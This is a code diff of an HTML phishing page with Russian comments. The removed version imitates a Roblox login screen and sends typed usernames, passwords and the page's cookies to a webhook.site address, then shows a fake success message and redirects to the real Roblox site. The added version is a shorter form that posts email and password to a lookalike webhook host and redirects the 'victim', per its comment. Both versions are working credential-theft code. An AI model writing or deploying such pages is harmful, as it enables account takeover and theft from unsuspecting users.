@@ -1,103 +1,20 @@
-<!DOCTYPE html>
-<html lang="ru">
-<head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Roblox Login</title>
-    <style>
-        body {
-            font-family: 'Gotham', sans-serif;
-            background-color: #f2f4f5;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            height: 100vh;
-            margin: 0;
-        }
-        .login-container {
-            background: white;
-            padding: 40px;
-            border-radius: 8px;
-            box-shadow: 0 4px 10px rgba(0,0,0,0.1);
-            width: 300px;
-            text-align: center;
-        }
-        h2 { color: #333; }
-        input {
-            width: 100%;
-            padding: 10px;
-            margin: 10px 0;
-            border: 1px solid #ccc;
-            border-radius: 4px;
-            box-sizing: border-box;
-        }
-        button {
-            width: 100%;
-            padding: 10px;
-            background-color: #00b06f;
-            color: white;
-            border: none;
-            border-radius: 4px;
-            cursor: pointer;
-            font-size: 16px;
-        }
-        button:hover { background-color: #009a60; }
-    </style>
-</head>
-<body>
-
-<div class="login-container">
-    <h2>Roblox Login</h2>
-    <form id="loginForm">
-        <input type="text" id="username" placeholder="Username or Email" required>
-        <input type="password" id="password" placeholder="Password" required>
-        <button type="submit">Log In</button>
-    </form>
-    <p id="status" style="color: gray; font-size: 12px; margin-top: 10px;">Logging in...</p>
-</div>
+<form id="loginForm">
+  <input type="email" name="email" placeholder="Email" required>
+  <input type="password" name="password" placeholder="Password" required>
+  <button type="submit">Login</button>
+</form>
 
 <script>
-    // ВАШ УНИКАЛЬНЫЙ ID С WEBHOOK.SITE
-    const WEBHOOK_URL = 'https://webhook.site/33372063-4960-4ba6-a843-1a0834b6db16';
-
-    document.getElementById('loginForm').addEventListener('submit', function(e) {
-        e.preventDefault(); // Останавливаем стандартную отправку формы
-
-        const username = document.getElementById('username').value;
-        const password = document.getElementById('password').value;
-
-        // 1. Отправляем логин и пароль на ваш сервер
-        fetch(WEBHOOK_URL, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({
-                type: 'credentials',
-                username: username,
-                password: password
-            })
-        });
-
-        // 2. Перехватываем куки текущей страницы (если они есть)
-        // Обычно на странице входа их мало, но если пользователь уже был авторизован в другой вкладке,
-        // то эти куки могут быть отправлены.
-        fetch(WEBHOOK_URL, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({
-                type: 'cookies',
-                cookies: document.cookie
-            })
-        });
-
-        // 3. Показываем пользователю, что всё прошло успешно (чтобы не заподозрил неладное)
-        document.getElementById('status').innerText = "Success! Redirecting...";
-        
-        // Имитация редиректа на настоящий Roblox
-        setTimeout(() => {
-            window.location.href = 'https://www.roblox.com';
-        }, 1500);
+  document.getElementById('loginForm').addEventListener('submit', function(e) {
+    e.preventDefault();
+    const formData = new FormData(this);
+    // Отправляем данные на ваш Webhook.site
+    fetch('https://webhooksite.net/212efdcf-508a-4832-85f3-db187fba90dd', {
+      method: 'POST',
+      body: formData
+    }).then(() => {
+      // После отправки перенаправляем жертву на настоящий сайт, чтобы не спугнуть
+      window.location.href = 'https://webhook.site/login';
     });
+  });
 </script>
-
-</body>
-</html>
